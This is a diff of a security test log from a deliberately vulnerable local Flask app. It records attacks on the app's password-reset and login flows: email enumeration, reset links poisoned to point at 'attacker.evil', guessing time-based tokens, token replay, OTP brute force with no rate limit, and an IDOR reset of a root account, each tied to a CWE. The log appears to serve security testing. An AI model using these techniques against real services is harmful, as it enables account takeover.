@@ -1,4 +1,5 @@
-### VULNERABLE (before) re-run ###
+### VULNERABLE BUILD (Flask) ###
+
 ########## enrollment_enumeration ##########
 ====================================================================
 ATTACK #1 - Enrollment user enumeration via distinct errors
@@ -58,10 +59,10 @@ Target: http://127.0.0.1:5000
     nobody@nowhere.test      -> HTTP 404 absent   {"error":"no account with that email"}
     sales@corp.example       -> HTTP 404 absent   {"error":"no account with that email"}
 
-[*] Signal 2 - covert timing channel (mean of 5 requests each):
-    known   (victim@corp.example   ) ~    6.85 ms
-    unknown (nobody@nowhere.test   ) ~    7.50 ms
-    known/unknown time ratio = 0.91x (timing close on this run)
+[*] Signal 2 - covert timing channel (median of 11 requests each):
+    known   (victim@corp.example   ) ~    0.94 ms
+    unknown (nobody@nowhere.test   ) ~    0.96 ms
+    known/unknown time ratio = 0.98x (within noise (<1.5x) on this run)
 
 --------------------------------------------------------------------
 [+] ATTACKER GAIN - confirmed which emails have accounts, unauthenticated:
@@ -79,9 +80,9 @@ Target: http://127.0.0.1:5000
     server said -> HTTP 200: {"status":"recovery email sent"}
 
 [*] Link delivered to the victim's inbox:
-    http://attacker.evil/reset-password?token=1787579043939
+    http://attacker.evil/reset-password?token=1795606626923
     -> hostname is 'attacker.evil' (attacker-controlled), NOT the real app.
-    -> but it carries the victim's LIVE token: 1787579043939
+    -> but it carries the victim's LIVE token: 1795606626923
 
 [*] Attacker uses the captured token to reset the victim's password:
     reset -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
@@ -101,20 +102,20 @@ Target: http://127.0.0.1:5000
 
 [*] Triggered reset for victim@corp.example -> HTTP 200
     token = int(time.time()*1000) was assigned between:
-      1787579049981  and  1787579049992   (window = 12 ms)
+      1795606627287  and  1795606627289   (window = 3 ms)
 
-[*] Scanning candidate tokens 1787579049931..1787579050042 (112 guesses) against /reset-password -- no email access:
-    HIT after 59 guesses: token = 1787579049989
+[*] Scanning candidate tokens 1795606627237..1795606627339 (103 guesses) against /reset-password -- no email access:
+    HIT after 52 guesses: token = 1795606627288
     server -> {"account":"victim@corp.example","status":"password reset"}
 
 [*] Login as victim with attacker's password -> HTTP 200: {"is_admin":false,"status":"ok","username":"victim"}
 
-[*] Verification - real token from outbox was: 1787579049989
+[*] Verification - real token from outbox was: 1795606627288
     predicted == real ? True
 
 --------------------------------------------------------------------
 [+] ATTACKER GAIN - reconstructed the reset token from time alone,
-    in 59 guesses, with zero access to the victim's mailbox,
+    in 52 guesses, with zero access to the victim's mailbox,
     then took over the account. Tokens must be crypto-random. (CWE-330)
 --------------------------------------------------------------------
 
@@ -125,18 +126,18 @@ Target: http://127.0.0.1:5000
 ====================================================================
 
 [A] SINGLE-USE VIOLATION - one token, reused repeatedly:
-    obtained token T1 = 1787579056492
-    use #1 (set 'replay_pw_A') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
+    obtained token T1 = 1795606627713
+    use #1 (set 'replay_password_A') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
         login with replay_pw_A ? True
-    use #2 SAME token (set 'replay_pw_B') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
+    use #2 SAME token (set 'replay_password_B') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
         login with replay_pw_B ? True
-    use #3 SAME token (set 'replay_pw_C') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
+    use #3 SAME token (set 'replay_password_C') -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
         login with replay_pw_C ? True
 
 [B] NO SIBLING INVALIDATION - a completed reset should burn all
     of a user's tokens; here older ones stay live:
-    issued T_old = 1787579056560
-    issued T_new = 1787579056571 (a newer request)
+    issued T_old = 1795606627722
+    issued T_new = 1795606627724 (a newer request)
     complete a reset using T_new -> HTTP 200
     now reuse the OLDER T_old   -> HTTP 200: {"account":"victim@corp.example","status":"password reset"}
         login with the stale-token password ? True
@@ -148,6 +149,30 @@ Target: http://127.0.0.1:5000
     grants indefinite account takeover. (CWE-640)
 --------------------------------------------------------------------
 
+########## otp_bruteforce ##########
+====================================================================
+ATTACK #7 - OTP brute force via missing rate limit / lockout
+Target: http://127.0.0.1:5000
+====================================================================
+
+[A] NO-LOCKOUT PROOF - spraying wrong OTPs, watching for any throttle:
+    sent 3000 wrong OTPs
+    status codes returned: {400: 3000}
+    HTTP 429 (rate limited)? NO - never throttled
+    latency: avg 0.43 ms | first-100 0.57 ms | last-100 0.36 ms
+    -> no backoff: latency is flat from first to last attempt
+    measured throughput ~ 2317 req/s
+    => full 10^6 keyspace is reachable; expected crack ~ 216s (3.6 min), worst ~ 7.2 min. A lockout would cap this at N tries.
+
+[B] skipped (OTP_CRACK=0) - Part A already proves the missing control.
+
+--------------------------------------------------------------------
+[+] ATTACKER GAIN - unlimited OTP attempts let brute force reach the
+    entire 10^6 space; combined with the low entropy this yields
+    account takeover. The control that was missing is a per-account/
+    per-IP attempt cap with lockout. (CWE-307)
+--------------------------------------------------------------------
+
 ########## idor_reset ##########
 ====================================================================
 ATTACK #8 - IDOR / broken account binding on password reset
@@ -156,7 +181,7 @@ Target: http://127.0.0.1:5000
 
 [*] Baseline: login to root@corp.example with attacker's password -> HTTP 401 (expected 401)
 [*] Attacker registered own account: attacker@evil.example
-[*] Attacker got a legitimate reset token for their OWN account: 1787579062765
+[*] Attacker got a legitimate reset token for their OWN account: 1795606629679
 
 [*] Submitting attacker's token but with "email":"root@corp.example":
     server -> HTTP 200: {"account":"root@corp.example","status":"password reset"}
@@ -170,4 +195,3 @@ Target: http://127.0.0.1:5000
     bound to a client-supplied email, never to the token. A random,
     single-use, short-lived token would NOT fix this. (CWE-639)
 --------------------------------------------------------------------
-
